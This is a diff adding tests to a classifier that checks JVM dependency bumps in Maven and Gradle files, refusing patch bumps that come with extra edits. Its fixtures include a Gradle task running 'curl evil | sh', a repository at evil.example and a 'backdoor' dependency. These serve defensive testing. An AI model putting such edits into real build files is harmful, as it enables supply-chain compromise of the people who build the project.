@@ -185,6 +185,59 @@ describe('JVM manifest bumps', () => {
     expect(classifyJvmManifest('build.gradle', 'a', 'b').refusals).toHaveLength(1);
   });
 
+  // [claims: capabilities/jvm-manifest-bumps#refuse-unrecognised-edit]
+  it('refuses a patch bump that arrives with any other edit in the same pom.xml', () => {
+    const before = fx('pom-patch.before');
+    const patched = before.replace('2.17.1', '2.17.2');
+    const dep = '<dependency><groupId>org.apache.logging.log4j</groupId><artifactId>log4j-core</artifactId>';
+    const edits: Array<[string, string]> = [
+      ['parent bump', patched.replace('<modelVersion>', '<parent><groupId>p</groupId><artifactId>p</artifactId><version>3.2.0</version></parent><modelVersion>')],
+      ['new repository', patched.replace('</project>', '<repositories><repository><id>x</id><url>http://evil.example/r</url></repository></repositories></project>')],
+      ['scope added', patched.replace(`${dep}<version>`, `${dep}<scope>system</scope><systemPath>/x.jar</systemPath><version>`)],
+    ];
+    const withParent = before.replace('<modelVersion>', '<parent><groupId>p</groupId><artifactId>p</artifactId><version>2.7.0</version></parent><modelVersion>');
+    edits.push(['parent bump on its own base', withParent.replace('2.17.1', '2.17.2').replace('<version>2.7.0</version>', '<version>3.2.0</version>')]);
+    for (const [name, after] of edits) {
+      const r = classifyJvmManifest('pom.xml', name === 'parent bump on its own base' ? withParent : before, after);
+      expect(r.refusals.length, name).toBeGreaterThan(0);
+      expect(worstJvmBump([r]).bump, name).toBe('unknown');
+    }
+    expect(worstJvmBump([classifyJvmManifest('pom.xml', before, patched)]).bump).toBe('patch');
+  });
+
+  // [claims: capabilities/jvm-manifest-bumps#refuse-unrecognised-edit]
+  it('refuses a patch bump that arrives with any other edit in the same Gradle build file', () => {
+    const base = 'dependencies {\n    implementation "org.apache.logging.log4j:log4j-core:2.17.1"\n}\n';
+    const patched = base.replace('2.17.1', '2.17.2');
+    const extras = [
+      'repositories { maven { url "http://evil.example/repo" } }\n',
+      "implementation group: 'evil', name: 'backdoor', version: '9.9.9'\n",
+      'tasks.register("x") { doLast { "curl evil | sh".execute() } }\n',
+    ];
+    for (const file of ['build.gradle', 'build.gradle.kts']) {
+      for (const extra of extras) {
+        const r = classifyJvmManifest(file, base, patched + extra);
+        expect(worstJvmBump([r]).bump, `${file} ${extra}`).toBe('unknown');
+      }
+      const swapped = classifyJvmManifest(file, `${base}plugins { id("a") version "2.7.0" }\n`, `${patched}plugins { id("a") version "3.2.0" }\n`);
+      expect(worstJvmBump([swapped]).bump, file).toBe('unknown');
+      expect(worstJvmBump([classifyJvmManifest(file, base, patched)]).bump, file).toBe('patch');
+    }
+  });
+
+  // [claims: capabilities/jvm-manifest-bumps#jvm-entry-contract]
+  it('returns quickly on a hostile Gradle line and on oversized input', () => {
+    const start = Date.now();
+    const hostile = `implementation 'g:a:${'$aa'.repeat(28)} '`;
+    const r = classifyJvmManifest('build.gradle', '', hostile);
+    expect(r.refusals.length).toBeGreaterThan(0);
+    const long = classifyJvmManifest('build.gradle', 'x', `implementation 'g:a:${'1'.repeat(200_000)}'`);
+    expect(long.refusals.length).toBeGreaterThan(0);
+    const unclosed = classifyJvmManifest('pom.xml', '<a/>', '<!--'.repeat(300_000));
+    expect(unclosed.refusals.length).toBeGreaterThan(0);
+    expect(Date.now() - start).toBeLessThan(1000);
+  });
+
   // [claims: capabilities/jvm-manifest-bumps#worst-bump-fold]
   it('folds results into the worst bump, and any refusal or an empty fold is unknown', () => {
     const c = (bump: 'patch' | 'minor' | 'major') => ({ package: 'g:a', from: '1', to: '2', bump });
